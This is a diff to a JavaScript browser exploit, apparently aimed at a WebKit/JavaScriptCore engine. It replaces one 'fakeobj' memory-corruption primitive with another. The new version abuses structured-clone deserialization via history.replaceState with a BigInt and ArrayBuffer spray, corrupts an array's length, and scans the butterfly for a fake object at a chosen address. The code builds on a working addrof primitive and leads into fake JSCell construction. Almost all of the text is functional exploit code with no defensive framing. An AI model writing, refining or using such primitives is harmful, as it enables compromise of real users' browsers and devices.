@@ -421,96 +421,83 @@ var arw = {
     if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
     logger.info('addrof works !!');
 
-    // === SSV-BASED FAKEOBJ (core.js approach — duplicate reference, no BigInt) ===
+    // === SSV-BASED FAKEOBJ (BigInt trigger, minimal memory, butterfly scan) ===
     function fakeobj(addr) {
-      logger.debug('fakeobj: building SSV graph (core.js style)...');
-      var FILLER_COUNT = 0xfffd;
-      var fillerGraph = new Array(FILLER_COUNT);
-      for (var i = 0; i < FILLER_COUNT; i++) fillerGraph[i] = {};
+      logger.debug('fakeobj: building BigInt SSV (minimal spray)...');
+      var crafted = new Array(0x10000);
+      var spray = new Array(crafted.length - 3);
+      spray[0] = BigInt(1);
+      spray[1] = new ArrayBuffer(0x100000);
+      spray[2] = new ArrayBuffer(0x100000);
+      crafted[0] = spray;
+      crafted[1] = {};
+      crafted[2] = crafted;
+      crafted[crafted.length - 6] = -64000;
 
-      var referenceTarget = { marker: 0x51515151 };
-      var outerGraph = new Array(0x10000);
-      outerGraph[0] = fillerGraph;
-      outerGraph[1] = referenceTarget;
-      outerGraph[2] = referenceTarget;
-      outerGraph[0xffff] = -64000;
+      var v1 = new Uint32Array(spray[1]);
+      var v2 = new Uint32Array(spray[2]);
+      for (var j = 0; j < v1.length; j += 2) {
+        v1[j] = addr.lo;
+        v1[j + 1] = addr.hi;
+      }
+      v2.set(v1);
+      v1 = null; v2 = null;
 
-      logger.debug('fakeobj: storing SSV graph...');
-      history.replaceState(outerGraph, '');
+      logger.debug('fakeobj: calling history.replaceState...');
+      history.replaceState(crafted, '');
 
-      var hasChannel = typeof MessageChannel !== 'undefined';
-      logger.debug('fakeobj: MessageChannel=' + hasChannel);
+      var corrupted;
+      try {
+        corrupted = history.state;
+      } catch (e) {
+        history.replaceState(null, '');
+        throw new Error('fakeobj: deserialize error: ' + e.message);
+      }
 
-      var PROFILES = [
-        { bfly: 0x60000, early: 0x60000, pred: 0x80000, fin: 0x80010 },
-        { bfly: 0x100000, early: 0x100000, pred: 0x80000, fin: 0x100000 },
-        { bfly: 0x20000, early: 0x20000, pred: 0x20000, fin: 0x20000 },
-      ];
+      var len = corrupted.length;
+      logger.debug('fakeobj: len=' + len + ' (want > 65536)');
 
-      var candidate = null;
-      for (var pi = 0; pi < PROFILES.length && candidate === null; pi++) {
-        var P = PROFILES[pi];
-        logger.debug('fakeobj: profile ' + pi + ' bfly=0x' + P.bfly.toString(16));
+      if (len <= 0x10000) {
+        history.replaceState(null, '');
+        throw new Error('fakeobj: length not corrupted (' + len + ')');
+      }
 
-        var channel = null;
-        if (hasChannel) {
-          try { channel = new MessageChannel(); channel.port2.close(); }
-          catch (e) { channel = null; }
+      logger.info('fakeobj: length corrupted to ' + len + '! Scanning butterfly...');
+
+      var fake = null;
+      var scanEnd = Math.min(len, 0x10000 + 500);
+      for (var idx = 2; idx < scanEnd; idx++) {
+        try {
+          var val = corrupted[idx];
+          if (val !== undefined && val !== null && typeof val === 'object' && !Array.isArray(val)) {
+            fake = val;
+            logger.debug('fakeobj: found object at index ' + idx);
+            break;
+          }
+        } catch (e) {}
+      }
+
+      if (fake === null) {
+        for (idx = 2; idx < scanEnd; idx += 8) {
+          try {
+            var val2 = corrupted[idx];
+            if (val2 !== undefined && val2 !== null && typeof val2 === 'object') {
+              fake = val2;
+              logger.debug('fakeobj: found object at index ' + idx + ' (wide scan)');
+              break;
+            }
+          } catch (e) {}
         }
-
-        var drains = [];
-        for (i = 0; i < 8; i++) drains.push(new ArrayBuffer(0x4000));
-
-        var slab = new ArrayBuffer(0x100000);
-        if (channel) try { channel.port1.postMessage(0, [slab]); } catch (e) {}
-        slab = null;
-
-        var bfly1 = new ArrayBuffer(P.bfly);
-        var bfly2 = new ArrayBuffer(P.bfly);
-        var sep = new ArrayBuffer(0x8000);
-        var early = new ArrayBuffer(P.early);
-        var guard = new ArrayBuffer(0x40000);
-        var pred = new ArrayBuffer(P.pred);
-        var finalH = new ArrayBuffer(P.fin);
-
-        var predView = new Uint32Array(pred);
-        for (var j = 0; j < predView.length; j += 2) {
-          predView[j] = addr.lo;
-          predView[j + 1] = addr.hi;
-        }
-
-        if (channel) {
-          try { channel.port1.postMessage(0, [bfly1, bfly2, early, finalH]); }
-          catch (e) {}
-        }
-
-        var result = history.state;
-        var len = result.length;
-        var isDup = (result[1] === result[2]);
-
-        logger.debug('fakeobj p' + pi + ': len=' + len + ' dup=' + isDup);
-
-        if (!isDup) {
-          candidate = result[2];
-          result[2] = undefined;
-          logger.info('fakeobj: SSV confusion fired on profile ' + pi + ' (len=' + len + ')');
-        }
-        result = null;
-
-        if (candidate !== null) break;
-        for (i = 0; i < drains.length; i++) drains[i] = null;
-        drains = null; sep = null; guard = null; pred = null; predView = null;
       }
 
       history.replaceState(null, '');
-      for (i = 0; i < fillerGraph.length; i++) fillerGraph[i] = null;
-      fillerGraph.length = 0;
-      outerGraph.length = 0;
+      spray[1] = null; spray[2] = null;
+      spray.length = 0; crafted[0] = null;
 
-      if (candidate === null) {
-        throw new Error('fakeobj: SSV confusion did not fire (' + PROFILES.length + ' profiles tried)');
+      if (fake === null) {
+        throw new Error('fakeobj: no object in butterfly (scanned ' + (scanEnd - 2) + ' slots)');
       }
-      return candidate;
+      return fake;
     }
 
     // === BUILD FAKE JSCELL ===
